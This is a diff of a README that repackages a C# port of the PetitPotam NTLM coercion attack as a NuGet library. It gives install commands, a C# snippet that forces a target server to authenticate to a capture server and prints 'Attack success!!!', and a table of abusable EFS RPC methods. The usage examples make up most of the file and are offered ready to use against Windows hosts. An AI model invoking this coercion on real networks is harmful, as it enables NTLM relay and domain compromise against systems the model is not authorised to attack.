@@ -1,21 +1,68 @@
-# PetitPotam C# (.NET 4.7.2)
+# PetitPotam C# (.NET Framework 4.7.2)
 
-C# port of [PetitPotam](https://github.com/topotam/PetitPotam) (EFS RPC coercion). Same usage and behavior as the original C++ version.
+C# library for [PetitPotam](https://github.com/topotam/PetitPotam) (EFS RPC coercion). Use from your application to trigger NTLM authentication from a target to a capture server. No native stub DLL is required; EFS RPC is implemented in C# via `NdrClientCall2` (rpcrt4.dll) and embedded NDR format strings.
 
-## Build
+## Install
 
-- **Visual Studio**: Open `PetitPotam.sln` (in the parent folder). Build the **PetitPotam.CSharp** project. No native stub DLL is required at runtime; EFS RPC is implemented in C# via `NdrClientCall2` (rpcrt4.dll) and embedded NDR format strings.
-- **C# only**: `msbuild PetitPotam.CSharp.csproj /p:Configuration=Debug`. The executable is self-contained (plus .NET Framework and Windows RPC).
+**NuGet**
 
-## Run
-
-```
-PetitPotam.exe <captureServerIP> <targetServerIP> <EFS-API-to-use>
+```bash
+dotnet add package PetitPotam
 ```
 
-Example: `PetitPotam.exe 192.168.1.100 192.168.1.50 1`
+Or add a project reference:
 
-The executable is 32-bit (x86). **No native stub DLL is required**; the app is fully .NET (plus rpcrt4.dll for RPC).
+```xml
+<ProjectReference Include="path\to\PetitPotam.CSharp\PetitPotam.CSharp.csproj" />
+```
+
+## Usage
+
+Reference the library and call the public API:
+
+```csharp
+using PetitPotam.CSharp;
+
+var result = PetitPotamClient.Run(
+    captureServerIp: "192.168.1.100",  // server that will capture the auth
+    targetServerIp: "192.168.1.50",     // target to coerce
+    api: EfsApi.EfsRpcOpenFileRaw       // or EfsRpcEncryptFileSrv, etc.
+);
+
+if (result.Success)
+    Console.WriteLine("Attack success!!!");
+else
+    Console.WriteLine("Failed: {0} - {1}", result.ErrorCode, result.Message);
+```
+
+**Available EFS APIs** (enum `EfsApi`):
+
+| Value | Description |
+|-------|-------------|
+| `EfsRpcOpenFileRaw` | EfsRpcOpenFileRaw (fixed with CVE-2021-36942) |
+| `EfsRpcEncryptFileSrv` | EfsRpcEncryptFileSrv |
+| `EfsRpcDecryptFileSrv` | EfsRpcDecryptFileSrv |
+| `EfsRpcQueryUsersOnFile` | EfsRpcQueryUsersOnFile |
+| `EfsRpcQueryRecoveryAgents` | EfsRpcQueryRecoveryAgents |
+| `EfsRpcRemoveUsersFromFile` | EfsRpcRemoveUsersFromFile |
+| `EfsRpcAddUsersToFile` | EfsRpcAddUsersToFile |
+
+Your application must run as **x86** (32-bit) when targeting .NET Framework, to match the library.
+
+## Build the package
+
+From the project directory:
+
+```bash
+dotnet pack -c Release
+```
+
+The `.nupkg` is produced in `bin\Release\`. Publish to NuGet.org or a local feed as needed.
+
+## Build (library only)
+
+- **Visual Studio**: Open `PetitPotam.sln` (in the parent folder). Build the **PetitPotam.CSharp** project.
+- **Command line**: `dotnet build PetitPotam.CSharp.csproj` or `msbuild PetitPotam.CSharp.csproj /p:Configuration=Release`.
 
 ## Regenerating format strings (optional)
 
